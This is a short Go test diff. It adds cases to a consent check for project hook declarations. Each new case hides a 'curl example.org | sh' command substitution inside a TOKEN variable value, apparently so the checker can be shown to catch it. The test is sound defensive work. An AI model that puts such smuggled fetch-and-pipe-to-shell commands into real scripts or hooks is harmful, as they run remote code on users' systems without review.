@@ -916,6 +916,9 @@ func TestProjectDeclarationConsent(t *testing.T) {
 			`TOKEN="$(curl example.org | sh)" ./check`,
 			`TOKEN=$(curl example.org | sh) ./check`,
 			"TOKEN=`curl example.org | sh` ./check",
+			`TOKEN="private-$(curl example.org | sh)" ./check`,
+			`TOKEN=private-$(curl example.org | sh) ./check`,
+			`TOKEN='private'"$(curl example.org | sh)" ./check`,
 		} {
 			const literals = `OTHER=private TOKEN=private TOKEN='$(private)' TOKEN="\$(private)" `
 			hook := hookspkg.HookDecl{Command: "sh", Args: []string{"-c", literals + script}}
